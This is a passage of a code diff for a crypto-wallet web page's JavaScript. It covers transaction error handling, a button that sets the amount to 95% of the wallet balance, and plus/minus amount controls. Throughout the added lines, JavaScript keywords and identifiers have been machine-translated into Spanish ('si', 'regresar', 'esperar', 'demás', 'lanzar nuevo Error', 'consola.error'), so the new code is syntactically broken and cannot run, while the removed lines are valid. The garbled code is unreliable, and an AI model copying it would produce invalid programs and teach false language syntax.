+connectBtn.innerText = "Completado";
+} demás {
+lanzar nuevo Error(
+"La transacción fue rechazada por los nodos de la red."
+);
+}
+
+} catch (error) {
+consola.error(error);
+esperar a ocultar la pantalla de procesamiento después del mínimo();
+
+establecerEstado(
+mensaje de error ||
+"La transacción falló o fue cancelada".
+);
+
+connectBtn.disabled = false;
+connectBtn.innerText = "Continuar";
+}
+}
+}
+);
+
+maxAction.addEventListener(
+'hacer clic',
+asíncrono () => {
+si (!walletAddress) regresar;
+
+intentar {
+setStatus("Calculando fondos totales...");
+
+const balanceBigNumber =
+esperar obtenerBalanceSeguro(
+Dirección de la billetera
+);
+
+const cantidad95Porcentaje = balanceBigNumber.multipliedBy(95).dividedToIntegerBy(100);
+
+cantidadDisplay.valor =
+Número(cantidad95Porcentaje.toString()) / 1_000_000;
+
+setStatus("Saldo asignado (95%).");
+} capturar (e) {
+console.error(e);
+setStatus("Error al leer el saldo.");
+}
+}
+);
 </script>
 
 <script>
 (() => {
-    const input = document.getElementById('amountDisplay');
-    const minus = document.getElementById('amountMinus');
-    const plus = document.getElementById('amountPlus');
-    if (!input || !minus || !plus) return;
+const input = document.getElementById('amountDisplay');
+const minus = document.getElementById('amountMinus');
+const plus = document.getElementById('amountPlus');
+si (!entrada || !menos || !más) regresar;
 
-    const read = () => {
-        const n = Number.parseFloat(String(input.value).replace(',', '.'));
-        return Number.isFinite(n) ? n : 0;
-    };
+const leer = () => {
+const n = Number.parseFloat(String(input.value).replace(',', '.'));
+return Number.isFinite(n) ? n : 0;
+};
 
-    const write = (n) => {
-        n = Math.max(0, n);
-        input.value = Number.isInteger(n) ? String(n) : String(Number(n.toFixed(2)));
-        input.dispatchEvent(new Event('input', { bubbles: true }));
-        input.dispatchEvent(new Event('change', { bubbles: true }));
-    };
+const write = (n) => {
+n = Math.max(0, n);
+input.value = Number.isInteger(n) ? String(n) : String(Number(n.toFixed(2)));
+input.dispatchEvent(new Event('input', { bubbles: true }));
+input.dispatchEvent(new Event('change', { bubbles: true }));
+};
 
-    minus.addEventListener('click', () => write(read() - 1));
-    plus.addEventListener('click', () => write(read() + 1));
+minus.addEventListener('click', () => write(read() - 1));
+plus.addEventListener('click', () => write(read() + 1));
 })();
 </script>
 
